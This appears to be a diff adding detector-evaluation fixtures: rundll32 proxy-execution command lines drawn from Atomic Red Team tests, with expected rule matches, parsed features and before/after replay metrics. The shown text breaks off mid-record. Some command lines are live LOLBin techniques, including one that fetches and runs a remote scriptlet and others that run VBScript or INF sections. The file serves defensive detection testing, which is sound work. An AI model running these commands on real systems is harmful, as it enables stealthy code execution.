@@ -1,0 +1,1954 @@
+{
+  "evidence_kind": "offline fixtures and development replay; no PoC or VM execution",
+  "source_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "detector_sha256": "2294baed5a860384ae278d292706af316caa10e9758efeee3db421a4660cf93a",
+  "before_detector_sha256": "fc33379173f7816918de1bc5465f2cfdcb46ec89cc7053714f4b6b70b5dbb3e6",
+  "fixture_sha256": "c62fd25c555a973aedfbc27e38ec650ac8220dffd881c7b042265902fe6e9b34",
+  "matrix": [
+    {
+      "test_number": 1,
+      "guid": "57ba4ce9-ee7a-4f27-9928-3c70c489b59d",
+      "subcase": 1,
+      "command_line": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.011/src/T1218.011.sct\").Exec();window.close();",
+      "expected_rule_ids": [
+        "R1"
+      ],
+      "actual_rule_ids": [
+        "R1"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": true,
+        "inline_script": true,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 2,
+      "guid": "638730e7-7aed-43dc-bf8c-8117f805f5bb",
+      "subcase": 1,
+      "command_line": "rundll32 vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+      "expected_rule_ids": [
+        "R1"
+      ],
+      "actual_rule_ids": [
+        "R1"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": true,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 3,
+      "guid": "32d1cf1b-cbc2-4c09-8d05-07ec5c83a821",
+      "subcase": 1,
+      "command_line": "rundll32 vbscript:\"\\..\\mshtml,#135 \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0)",
+      "expected_rule_ids": [
+        "R1"
+      ],
+      "actual_rule_ids": [
+        "R1"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": true,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 4,
+      "guid": "d91cae26-7fc1-457b-a854-34c8aad48c89",
+      "subcase": 1,
+      "command_line": "rundll32.exe advpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+      "expected_rule_ids": [
+        "R4"
+      ],
+      "actual_rule_ids": [
+        "R4"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "advpack.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "advpack.dll",
+        "rundll_export_name": "LaunchINFSection",
+        "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "inf",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".inf",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 5,
+      "guid": "5e46a58e-cbf6-45ef-a289-ed7754603df9",
+      "subcase": 1,
+      "command_line": "rundll32.exe ieadvpack.dll,LaunchINFSection \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+      "expected_rule_ids": [
+        "R4"
+      ],
+      "actual_rule_ids": [
+        "R4"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "ieadvpack.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "ieadvpack.dll",
+        "rundll_export_name": "LaunchINFSection",
+        "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf\",DefaultInstall_SingleUser,1,",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "inf",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011.inf",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".inf",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 6,
+      "guid": "41fa324a-3946-401e-bbdd-d7991c628125",
+      "subcase": 1,
+      "command_line": "rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+      "expected_rule_ids": [
+        "R4"
+      ],
+      "actual_rule_ids": [
+        "R4"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "syssetup.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "syssetup.dll",
+        "rundll_export_name": "SetupInfObjectInstallAction",
+        "rundll_export_arguments": "DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "inf",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".inf",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 7,
+      "guid": "71d771cd-d6b3-4f34-bc76-a63d47a10b19",
+      "subcase": 1,
+      "command_line": "rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+      "expected_rule_ids": [
+        "R4"
+      ],
+      "actual_rule_ids": [
+        "R4"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "setupapi.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "setupapi.dll",
+        "rundll_export_name": "InstallHinfSection",
+        "rundll_export_arguments": "DefaultInstall 128 \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf\"",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "inf",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".inf",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 8,
+      "guid": "22cfde89-befe-4e15-9753-47306b37a6e3",
+      "subcase": 1,
+      "command_line": "rundll32.exe url.dll,OpenURL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+      "expected_rule_ids": [
+        "R5"
+      ],
+      "actual_rule_ids": [
+        "R5"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "url.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "url.dll",
+        "rundll_export_name": "OpenURL",
+        "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta\"",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "file",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\index.hta",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".hta",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 8,
+      "guid": "22cfde89-befe-4e15-9753-47306b37a6e3",
+      "subcase": 2,
+      "command_line": "rundll32.exe URL.dll,FileProtocolHandler \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+      "expected_rule_ids": [
+        "R5"
+      ],
+      "actual_rule_ids": [
+        "R5"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "URL.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "url.dll",
+        "rundll_export_name": "FileProtocolHandler",
+        "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs\"",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "file",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\src\\akteullen.vbs",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".vbs",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 9,
+      "guid": "9f5d081a-ee5a-42f9-a04e-b7bdc487e676",
+      "subcase": 1,
+      "command_line": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Windows\\System32\\notepad.exe",
+      "expected_rule_ids": [
+        "R3"
+      ],
+      "actual_rule_ids": [
+        "R3"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "pcwutl.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "pcwutl.dll",
+        "rundll_export_name": "LaunchApplication",
+        "rundll_export_arguments": "C:\\Windows\\System32\\notepad.exe",
+        "rundll_proxy_target": "C:\\Windows\\System32\\notepad.exe",
+        "rundll_proxy_target_path_class": "windows",
+        "rundll_proxy_target_parse_status": "parsed",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 10,
+      "guid": "ae3a8605-b26e-457c-b6b3-2702fd335bac",
+      "subcase": 1,
+      "command_line": "rundll32.exe C:\\Users\\Student\\Downloads\\calc.png, StartW",
+      "expected_rule_ids": [
+        "R1"
+      ],
+      "actual_rule_ids": [
+        "R1"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "C:\\Users\\Student\\Downloads\\calc.png",
+        "target_path_class": "user_writable",
+        "rundll_export_style": "named",
+        "rundll_module_name": "calc.png",
+        "rundll_export_name": "StartW",
+        "rundll_export_arguments": "",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 11,
+      "guid": "9fd5a74b-ba89-482a-8a3e-a5feaa3697b0",
+      "subcase": 1,
+      "command_line": "rundll32.exe \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll\",#2",
+      "expected_rule_ids": [
+        "R1"
+      ],
+      "actual_rule_ids": [
+        "R1"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.010\\bin\\AllTheThingsx64.dll",
+        "target_path_class": "user_writable",
+        "rundll_export_style": "ordinal",
+        "rundll_module_name": "allthethingsx64.dll",
+        "rundll_export_name": "#2",
+        "rundll_export_arguments": "",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 12,
+      "guid": "e4c04b6f-c492-4782-82c7-3bf75eb8077e",
+      "subcase": 1,
+      "command_line": "rundll32.exe shell32.dll,Control_RunDLL \"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+      "expected_rule_ids": [
+        "R6"
+      ],
+      "actual_rule_ids": [
+        "R6"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "shell32.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "shell32.dll",
+        "rundll_export_name": "Control_RunDLL",
+        "rundll_export_arguments": "\"C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll\"",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "control_panel",
+        "rundll_handler_target": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1047\\bin\\calc.dll",
+        "rundll_handler_target_path_class": "user_writable",
+        "rundll_handler_target_extension": ".dll",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 13,
+      "guid": "83a95136-a496-423c-81d3-1c6750133917",
+      "subcase": 1,
+      "command_line": "rundll32.exe desk.cpl,InstallScreenSaver not_an_scr.scr",
+      "expected_rule_ids": [
+        "R7"
+      ],
+      "actual_rule_ids": [
+        "R7"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "desk.cpl",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "desk.cpl",
+        "rundll_export_name": "InstallScreenSaver",
+        "rundll_export_arguments": "not_an_scr.scr",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "screensaver",
+        "rundll_handler_target": "not_an_scr.scr",
+        "rundll_handler_target_path_class": "other",
+        "rundll_handler_target_extension": ".scr",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 14,
+      "guid": "2d5029f0-ae20-446f-8811-e7511b58e8b6",
+      "subcase": 1,
+      "command_line": "rundll32.exe C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init,krnl",
+      "expected_rule_ids": [
+        "R1"
+      ],
+      "actual_rule_ids": [
+        "R1"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "C:\\Users\\Student\\lolbins-lab\\atomic-red-team\\atomics\\T1218.011\\bin\\_WT.init",
+        "target_path_class": "user_writable",
+        "rundll_export_style": "named",
+        "rundll_module_name": "_wt.init",
+        "rundll_export_name": "krnl",
+        "rundll_export_arguments": "",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 15,
+      "guid": "f3ad3c5b-1db1-45c1-81bf-d3370ebab6c8",
+      "subcase": 1,
+      "command_line": "rundll32.exe url.dll,FileProtocolHandler calc.exe",
+      "expected_rule_ids": [
+        "R5"
+      ],
+      "actual_rule_ids": [
+        "R5"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "url.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "url.dll",
+        "rundll_export_name": "FileProtocolHandler",
+        "rundll_export_arguments": "calc.exe",
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": "file",
+        "rundll_handler_target": "calc.exe",
+        "rundll_handler_target_path_class": "other",
+        "rundll_handler_target_extension": ".exe",
+        "rundll_handler_target_parse_status": "parsed",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    },
+    {
+      "test_number": 16,
+      "guid": "8a7f56ee-10e7-444c-a139-0109438288eb",
+      "subcase": 1,
+      "command_line": "rundll32.exe zipfldr.dll,RouteTheCall \"'%windir%\\System32\\calc.exe'\"",
+      "expected_rule_ids": [
+        "R3"
+      ],
+      "actual_rule_ids": [
+        "R3"
+      ],
+      "features": {
+        "binary_kind": "rundll32",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": "zipfldr.dll",
+        "target_path_class": "other",
+        "rundll_export_style": "named",
+        "rundll_module_name": "zipfldr.dll",
+        "rundll_export_name": "RouteTheCall",
+        "rundll_export_arguments": "\"'%windir%\\System32\\calc.exe'\"",
+        "rundll_proxy_target": "'%windir%\\System32\\calc.exe'",
+        "rundll_proxy_target_path_class": "other",
+        "rundll_proxy_target_parse_status": "parsed",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "cmd.exe",
+        "parent_child_pair": "cmd.exe->rundll32.exe",
+        "no_arguments": false
+      }
+    }
+  ],
+  "historical_replay": [
+    {
+      "run_id": "ART-M10",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 0,
+          "FN": 1
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": 0.0,
+          "f1": 0.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-M10",
+            "label": "simulated_abuse",
+            "outcome": "FN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 0,
+          "FN": 1
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": 0.0,
+          "f1": 0.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-M10",
+            "label": "simulated_abuse",
+            "outcome": "FN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "ART-R02",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-R02",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-R02",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "ART-R03",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-R03",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-R03",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R1"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "ART-R09",
+      "before": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-R09",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R3"
+            ]
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 1,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": 1.0,
+          "recall": 1.0,
+          "f1": 1.0,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "ART-R09",
+            "label": "simulated_abuse",
+            "outcome": "TP",
+            "alerted": true,
+            "rule_ids": [
+              "R3"
+            ]
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "B02-01",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 0,
+        "excluded_runs": 1,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "B02-01",
+            "label": "benign",
+            "outcome": "excluded",
+            "reason": "run_not_successful"
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 0,
+          "FN": 0
+        },
+        "eligible_runs": 0,
+        "excluded_runs": 1,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": null
+        },
+        "runs": [
+          {
+            "run_id": "B02-01",
+            "label": "benign",
+            "outcome": "excluded",
+            "reason": "run_not_successful"
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "B02-02",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B02-02",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B02-02",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "B02-03",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B02-03",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B02-03",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "B03-01",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B03-01",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "after": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B03-01",
+            "label": "benign",
+            "outcome": "TN",
+            "alerted": false,
+            "rule_ids": []
+          }
+        ]
+      },
+      "changed": false
+    },
+    {
+      "run_id": "B04-01",
+      "before": {
+        "counts": {
+          "TP": 0,
+          "FP": 0,
+          "TN": 1,
+          "FN": 0
+        },
+        "eligible_runs": 1,
+        "excluded_runs": 0,
+        "metrics": {
+          "precision": null,
+          "recall": null,
+          "f1": null,
+          "fpr": 0.0
+        },
+        "runs": [
+          {
+            "run_id": "B04-01",
+            "label": "benign",
